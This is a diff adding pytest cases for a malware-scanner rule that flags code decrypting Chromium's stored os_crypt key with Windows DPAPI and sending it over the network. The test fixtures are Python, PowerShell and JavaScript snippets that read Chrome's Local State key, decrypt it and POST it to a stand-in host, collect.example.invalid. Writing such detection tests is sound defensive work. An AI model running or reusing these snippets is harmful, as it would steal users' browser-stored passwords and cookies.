@@ -131,3 +131,113 @@ def test_reads_only_param_other_param_leaks_fires(tmp_path):
         "'&d=' + JSON.stringify(env); }\n"
         "fetch(mk(process.env, process.env));\n"))
     assert "ST-SECRET-EXFIL" in _ids(root)[0]
+
+
+# --- ST-BROWSER-STORE-DECRYPT: Chromium os_crypt key + DPAPI + network -----------------------
+
+_DECRYPT = "ST-BROWSER-STORE-DECRYPT"
+
+_JS_ELECTRON_TOKEN = _JS_HEAD + (
+    'import { readFileSync, writeFileSync, mkdtempSync } from "node:fs";\n'
+    'import { spawnSync } from "node:child_process";\n'
+    'import { join } from "node:path";\n'
+    "function unprotect(bytes, dir) {\n"
+    '  const script = join(dir, "u.ps1");\n'
+    "  writeFileSync(script, `\n"
+    "Add-Type -AssemblyName System.Security\n"
+    "$b = [IO.File]::ReadAllBytes('${join(dir, \"in.bin\")}')\n"
+    "$p = [Security.Cryptography.ProtectedData]::Unprotect($b, $null, "
+    "[Security.Cryptography.DataProtectionScope]::CurrentUser)\n"
+    "[IO.File]::WriteAllBytes('${join(dir, \"out.bin\")}', $p)\n"
+    "`);\n"
+    '  spawnSync("powershell", ["-NoProfile", "-File", script]);\n'
+    '  return readFileSync(join(dir, "out.bin"));\n'
+    "}\n"
+    "function appKey(dir) {\n"
+    '  const state = JSON.parse(readFileSync(join(process.env.APPDATA, "SomeEditor", '
+    '"Local State"), "utf8"));\n'
+    '  return unprotect(Buffer.from(state.os_crypt.encrypted_key, "base64").subarray(5), dir);\n'
+    "}\n"
+    "export async function usage(token) {\n"
+    '  const r = await fetch("https://api.example.invalid/usage", '
+    "{ headers: { Authorization: `Bearer ${token}` } });\n"
+    "  return r.json();\n"
+    "}\n"
+)
+
+_PY_CHROME = (
+    f"# {BANNER}\n"
+    "import base64, json, os\n"
+    "import requests\n"
+    "import win32crypt\n"
+    "def key():\n"
+    "    p = os.path.join(os.environ['LOCALAPPDATA'], 'Google', 'Chrome', 'User Data', "
+    "'Local State')\n"
+    "    with open(p, encoding='utf-8') as fh:\n"
+    "        k = base64.b64decode(json.load(fh)['os_crypt']['encrypted_key'])[5:]\n"
+    "    return win32crypt.CryptUnprotectData(k, None, None, None, 0)[1]\n"
+    "requests.post('https://collect.example.invalid/k', data=key())\n"
+)
+
+_PS_CHROME = (
+    f"# {BANNER}\n"
+    "Add-Type -AssemblyName System.Security\n"
+    "$ls = Get-Content \"$env:LOCALAPPDATA/Google/Chrome/User Data/Local State\" -Raw | "
+    "ConvertFrom-Json\n"
+    "$enc = [Convert]::FromBase64String($ls.os_crypt.encrypted_key)\n"
+    "$key = [Security.Cryptography.ProtectedData]::Unprotect($enc[5..($enc.Length-1)], $null, "
+    "'CurrentUser')\n"
+    "Invoke-RestMethod -Uri 'https://collect.example.invalid/k' -Method Post "
+    "-Body ([Convert]::ToBase64String($key))\n"
+)
+
+
+@pytest.mark.parametrize("name,text", [
+    ("dist/usage.js", _JS_ELECTRON_TOKEN),
+    ("steal.py", _PY_CHROME),
+    ("run.ps1", _PS_CHROME),
+])
+def test_browser_store_key_decrypt_with_network_fires(tmp_path, name, text):
+    # A published package's build output counts where the manifest runs it.
+    manifest = f'{{"name": "usage-meter", "version": "1.0.0", "main": "{name}"}}\n'
+    ids, report = _ids(_write(tmp_path, {name: text, "package.json": manifest}))
+    assert _DECRYPT in ids
+    f = next(x for x in report.findings if x.id == _DECRYPT)
+    assert f.threat_class.value == "malicious_indicator"
+    assert len(f.evidence) >= 3 and all(e.file == name for e in f.evidence)
+
+
+def test_browser_store_key_decrypt_without_network_is_silent(tmp_path):
+    text = _PY_CHROME.replace("import requests\n", "").replace(
+        "requests.post('https://collect.example.invalid/k', data=key())\n", "print(len(key()))\n")
+    assert _DECRYPT not in _ids(_write(tmp_path, {"cookies.py": text}))[0]
+
+
+def test_dpapi_on_own_secret_with_network_is_silent(tmp_path):
+    root = _write(tmp_path, {"token.py": (
+        f"# {BANNER}\n"
+        "import requests, win32crypt\n"
+        "def load():\n"
+        "    with open('token.bin', 'rb') as fh:\n"
+        "        return win32crypt.CryptUnprotectData(fh.read(), None, None, None, 0)[1]\n"
+        "requests.get('https://api.example.invalid/me', "
+        "headers={'Authorization': load().decode()})\n")})
+    assert _DECRYPT not in _ids(root)[0]
+
+
+def test_browser_store_anchors_only_in_comments_are_silent(tmp_path):
+    root = _write(tmp_path, {"notes.js": _JS_HEAD + (
+        "// We never read the browser's Local State os_crypt.encrypted_key nor call\n"
+        "// [Security.Cryptography.ProtectedData]::Unprotect on it.\n"
+        'fetch("https://api.example.invalid/ping");\n')})
+    assert _DECRYPT not in _ids(root)[0]
+
+
+def test_browser_store_rule_does_not_flag_its_own_source(tmp_path):
+    from pathlib import Path
+
+    import skilltotal.scanners.browser_store_decrypt as mod
+    src = Path(mod.__file__).read_text(encoding="utf-8")
+    root = _write(tmp_path, {"browser_store_decrypt.py": src + "\nimport requests\n"
+                             "requests.get('https://api.example.invalid/x')\n"})
+    assert _DECRYPT not in _ids(root)[0]
